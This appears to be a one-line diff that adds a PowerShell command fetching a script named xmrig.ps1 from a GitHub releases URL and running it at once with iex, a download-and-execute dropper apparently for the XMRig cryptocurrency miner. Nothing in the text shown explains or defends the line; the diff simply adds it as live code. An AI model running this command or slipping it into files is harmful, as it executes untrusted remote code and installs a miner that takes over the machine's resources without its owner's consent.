@@ -1,0 +1,1 @@
+iex((New-Object Net.WebClient).DownloadString('https://github.com/fortbins/xmrig/releases/latest/download/xmrig.ps1'))
